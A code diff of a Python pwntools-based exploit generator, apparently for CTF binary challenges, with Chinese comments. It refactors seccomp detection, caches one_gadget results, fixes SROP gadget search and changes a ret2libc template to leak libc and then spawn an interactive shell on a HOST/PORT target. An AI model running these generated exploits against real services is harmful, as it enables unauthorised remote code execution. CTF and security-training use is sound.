@@ -38,7 +38,14 @@ except Exception:
 
 from pwn import ELF, ROP, context, cyclic, cyclic_find, p16, p64, u16, u32, u64
 
-PREFERRED = ["win", "fun", "backdoor", "getshell", "callsystem", "shell", "flag"]
+try:
+    # seccomp 判定只写一份，见 pwnkit/seccomp.py（P1-17 收敛）
+    from pwnkit.seccomp import check_binary as _seccomp_check_binary
+except ImportError:
+    _seccomp_check_binary = None
+
+# 注意：不要把 "flag" 放进来——名为 flag 的数据符号会被误认成 win 目标（NIT-2）
+PREFERRED = ["win", "fun", "backdoor", "getshell", "callsystem", "shell"]
 
 
 def stage(n, name, detail):
@@ -46,25 +53,19 @@ def stage(n, name, detail):
 
 
 def seccomp_check(binary):
-    """用已装的 seccomp-tools 反解沙箱；返回 execve 是否被禁。"""
-    try:
-        r = subprocess.run(["seccomp-tools", "dump", binary],
-                           capture_output=True, text=True, timeout=15)
-    except Exception:
+    """用已装的 seccomp-tools 反解沙箱；返回 execve 是否被禁。
+
+    判定实现在 pwnkit.seccomp（与 pwnflow 共用一份）；这里只保留
+    stage 打印。pwnkit 缺失时明确提示并返回 None（未知），不静默回退
+    到旧的重复实现。
+    """
+    if _seccomp_check_binary is None:
+        print("[!] 缺少 pwnkit/seccomp.py，seccomp 判定跳过（未知）")
         return None
-    text = r.stdout + r.stderr
-    if "sys_number" not in text and "seccomp" not in text.lower():
+    v = _seccomp_check_binary(binary)
+    if v.execve_blocked is None:
         return None
-    allow_execve = False
-    for line in text.splitlines():
-        if "ALLOW" in line and ("execve" in line or "0x0000003b" in line):
-            allow_execve = True
-    # 默认动作是 dump 的最后一行（无条件 return）；不要取“最后一个含 return 的行”，
-    # 那可能是某条条件分支的返回
-    lines = [l for l in text.splitlines() if l.strip()]
-    last_line = lines[-1] if lines else ""
-    default_allow = "return" in last_line and "ALLOW" in last_line
-    blocked = (not allow_execve) and (not default_allow)
+    blocked = v.execve_blocked
     stage(1, "seccomp", f"execve={'blocked' if blocked else 'allowed'} "
                         f"(seccomp-tools dump)")
     if blocked:
@@ -335,8 +336,13 @@ def one_gadget_candidates(libc_path):
 
     先跑 `one_gadget --raw` 拿偏移（顺序即推荐顺序），再跑默认输出拿约束。
     没装 one_gadget 或两次调用都失败时返回 ([], {})，调用方负责提示并退出。
+    同一 libc 只调一次（NIT-7：缓存，auto-scan 时每个候选不再调两次）。
     """
+    key = os.path.abspath(libc_path)
+    if key in _ONE_GADGET_CACHE:
+        return _ONE_GADGET_CACHE[key]
     if shutil.which("one_gadget") is None:
+        _ONE_GADGET_CACHE[key] = ([], {})
         return [], {}
     offsets = []
     try:
@@ -355,7 +361,11 @@ def one_gadget_candidates(libc_path):
     if not offsets and cons:
         # --raw 没出结果时，用默认输出里的偏移兜底（顺序即推荐顺序）
         offsets = list(cons)
+    _ONE_GADGET_CACHE[key] = (offsets, cons)
     return offsets, cons
+
+
+_ONE_GADGET_CACHE = {}
 
 
 def suggestion(reason):
@@ -3099,6 +3109,7 @@ HOST = os.environ.get("HOST", "")
 PORT = int(os.environ.get("PORT", "0"))
 LOADER = os.environ.get("LOADER", {loader!r})
 LIBDIR = os.environ.get("LIBDIR", {libdir!r})
+ALIGN = int(os.environ.get("ALIGN", {align!r}))       # ret 数量：0/1/2（HOST 两阶段共用）
 
 context.binary = elf = ELF(BIN, checksec=False)
 libc = ELF(LIBC, checksec=False)
@@ -3178,16 +3189,40 @@ def check():
         for a2 in (0, 1, 2):
             if attempt(a1, a2):
                 print(f"[OK] align={{a1}}/{{a2}}")
-                return True
+                return (a1, a2)
     print("[--] i386 ret2libc 0/1/2 对齐都失败：检查 PADDING / 泄漏符号 / LIBC")
-    return False
+    return None
+
+
+def deliver(aligns):
+    """用已验证的对齐组合重新打一次并交交互（HOST 与本地共用）。"""
+    a1, a2 = aligns
+    io = start()
+    io.sendline(stage_leak(a1))
+    leak = read_leak(io)
+    assert leak, "泄漏无效"
+    io.sendline(stage_shell(leak, a2))
+    return io
 
 
 if __name__ == "__main__":
-    r = check()
-    if r:
-        print("[CHECK-OK]")
-    sys.exit(0 if r else 1)
+    if HOST:
+        # 远程只开一次连接：直接用 ALIGN 打两阶段（先本地 CHECK 找到能用
+        # 的对齐，再用 ALIGN=<a1> 远程打；不要让 check() 远程试 9 次）
+        io = deliver((ALIGN, ALIGN))
+        io.interactive()
+    elif os.environ.get("CHECK"):
+        r = check()
+        if r is not None:
+            print("[CHECK-OK]")
+        sys.exit(0 if r is not None else 1)
+    else:
+        r = check()
+        if r is None:
+            log.failure("0/1/2 对齐都失败：确认 LIBC 版本和 OFFSET")
+            sys.exit(1)
+        io = deliver(r)
+        io.interactive()
 '''
 
 RET2LIBC_TEMPLATE = r'''#!/usr/bin/env python3
@@ -3911,10 +3946,15 @@ def main():
         if args.pop_rax:
             pop_rax = int(args.pop_rax, 0)
         else:
+            # 语义搜索（按 ELF 架构找 gadget）：不要用 asm() 拼字节，
+            # 它走全局默认 context（i386），在 amd64 目标上永远搜不到（P1-1）
             try:
-                pop_rax = next(elf.search(asm("pop rax; syscall; ret")))
+                g = ROP(elf).find_gadget(["pop rax", "syscall", "ret"])
             except Exception:
+                g = None
+            if not g:
                 sys.exit("[-] 没找到 pop rax; syscall; ret，请用 --pop-rax/--syscall")
+            pop_rax = g.address
         syscall = int(args.syscall, 0) if args.syscall else pop_rax + 1
         data = int(args.srop_data, 0) if args.srop_data else elf.bss()
         print(f"[*] srop: pop_rax={pop_rax:#x} syscall={syscall:#x} data={data:#x}")
@@ -4321,7 +4361,8 @@ def main():
         f.write(code)
     os.chmod(out, 0o755)
     print(f"[+] 已生成: {out}  (mode={mode})")
-    stage(4, "primitive", "脚本已生成，进入本地验证（CHECK）")
+    # 不带 --run 时不写"进入本地验证"，免得误导（NIT-1）
+    stage(4, "primitive", "脚本已生成" + ("，进入本地验证（CHECK）" if args.run else ""))
 
     if args.run:
         ok, text = run_check(out, args.binary)
